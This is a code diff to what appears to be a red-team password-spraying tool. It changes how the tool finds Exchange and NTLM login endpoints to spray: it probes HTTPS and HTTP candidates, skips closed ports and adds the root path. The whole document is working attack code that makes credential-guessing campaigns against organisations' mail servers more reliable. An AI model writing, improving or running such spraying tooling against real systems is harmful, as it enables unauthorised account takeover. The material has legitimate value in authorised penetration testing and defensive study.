@@ -2507,7 +2507,7 @@ def write_hosts_file(results, path, roles=None):
 # Ranked HTTP endpoints for credential validation. Top entries give a clean
 # 200/401 oracle and lean on legacy auth (MailSniper / SprayingToolkit lineage).
 SPRAY_PATHS = [
-    "/EWS/Exchange.asmx", "/Microsoft-Server-ActiveSync/",
+    "/", "/EWS/Exchange.asmx", "/Microsoft-Server-ActiveSync/",
     "/Autodiscover/Autodiscover.xml", "/mapi/emsmdb/", "/rpc/", "/OAB/", "/owa/",
 ]
 
@@ -2638,18 +2638,24 @@ def spray_basic(host, port, use_tls, path, user, password, timeout=10):
         except Exception: pass
 
 
-def _spray_target_parts(t):
-    """(host, port, use_tls, path) from a bare host or URL (IPv6-aware)."""
+def _spray_candidates(t):
+    """Candidate (host, port, use_tls, path) tuples to probe for a sprayable
+    endpoint (IPv6-aware). A scheme or explicit port pins it down; a bare host
+    is ambiguous, so we try HTTPS/443 first and then HTTP/80 -- NTLM endpoints
+    live on either (this is why a bare host must not assume 443 only)."""
     if "://" in t:
         scheme = t.split("://", 1)[0].lower()
         rest = t.split("://", 1)[1].split("/", 1)[0]
         host, port = _split_host_port(rest)
-        port = port or (443 if scheme == "https" else 80)
+        use_tls = scheme == "https"
+        port = port or (443 if use_tls else 80)
         path = t.split("://", 1)[1][len(rest):] or None
-        return host, port, scheme == "https", path
+        return [(host, port, use_tls, path)]
     host, port = _split_host_port(t)
-    port = port or 443
-    return host, port, port != 80, None
+    if port:
+        tls = port not in (80, 8080, 8000)
+        return [(host, port, tls, None), (host, port, not tls, None)]
+    return [(host, 443, True, None), (host, 80, False, None)]
 
 
 def _learn_ntlm_domain(host, port, use_tls, path, timeout):
@@ -2757,17 +2763,31 @@ def run_spray(args):
     sys.stderr.write("[*] Resolving spray endpoints across %d target(s)...\n" % n_targets)
     endpoints = []  # (host, port, use_tls, path, domain)
     for t in _expand_targets(_iter_raw_targets(args)):
-        host, port, use_tls, path = _spray_target_parts(t)
-        ep, dom = pick_spray_endpoint(host, port, use_tls, args.auth, args.timeout,
-                                      forced_path=path or args.spray_path)
-        if not ep:
+        cands = _spray_candidates(t)
+        host = cands[0][0]
+        resolved = None
+        for ch, cp, ctls, cpath in cands:
+            # Skip a candidate whose port isn't open, so a closed 443 doesn't
+            # cost a full wordlist of timeouts before we try 80.
+            try:
+                _tcp_connect(ch, cp, min(args.timeout, 4)).close()
+            except Exception:
+                continue
+            ep, dom = pick_spray_endpoint(ch, cp, ctls, args.auth, args.timeout,
+                                          forced_path=cpath or args.spray_path)
+            if ep:
+                resolved = (ch, cp, ctls, ep, dom)
+                break
+        if not resolved:
             sys.stderr.write("[-] %s: no %s-capable endpoint found; skipping\n"
                              % (host, args.auth.upper()))
             continue
+        host, port, use_tls, ep, dom = resolved
         domain = args.domain or dom or ""
         endpoints.append((host, port, use_tls, ep, domain))
+        url = "%s://%s:%d%s" % ("https" if use_tls else "http", host, port, ep)
         sys.stderr.write("[+] %s -> spray %s via %s%s\n"
-                         % (host, args.auth.upper(), ep,
+                         % (host, args.auth.upper(), url,
                             "  (domain %s)" % domain if domain else ""))
     if not endpoints:
         sys.stderr.write("[!] No sprayable endpoints resolved; nothing to do.\n")
